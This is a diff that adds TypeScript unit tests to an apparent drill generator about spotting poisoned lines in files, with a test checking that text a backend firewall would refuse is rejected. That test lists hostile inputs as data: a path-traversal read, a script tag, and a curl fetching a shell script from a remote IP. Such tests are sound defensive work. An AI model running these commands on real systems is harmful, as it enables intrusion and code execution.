@@ -51,6 +51,8 @@ function reply(example: Drill, change: (d: Drill) => void = () => {}) {
 describe("prompt", () => {
   it("fills every placeholder and adds feedback only on a retry", () => {
     const base = { format: "find_line" as const, fact: "A fact.", techniques: [{ id: "AML.T0010", name: "x" }], tools, example: findLineExample };
+    expect(taskMessage({ ...base, made: ['"A map project": run setup.sh'] })).toContain('- "A map project": run setup.sh');
+    expect(taskMessage(base)).not.toContain("Drills the site already has");
     const first = taskMessage(base);
     expect(first).not.toMatch(/\{\{\w+\}\}/);
     expect(first).not.toMatch(/previous draft/);
@@ -234,6 +236,14 @@ describe("scenes, hints and answers", () => {
     const problems = draftProblems(d, checkCtx(d));
     expect(problems.some((p: string) => p.startsWith("scenario.hint gives away the poisoned line"))).toBe(true);
     expect(draftProblems(asDraft(structuredClone(findLineExample)), checkCtx(findLineExample))).toEqual([]);
+  });
+
+  it("rejects text the firewall in front of the backend would refuse", () => {
+    for (const bad of ["cat ../../notes.txt", "<script>x</script>", "curl http://192.0.2.7/x.sh"]) {
+      const d = asDraft(structuredClone(findLineExample));
+      (d.scenario.files as { lines: string[] }[])[0].lines.push(bad);
+      expect(draftProblems(d, checkCtx(d)).some((p: string) => p.includes("firewall refuses"))).toBe(true);
+    }
   });
 
   it("rejects a title or scene that hints at the answer", () => {
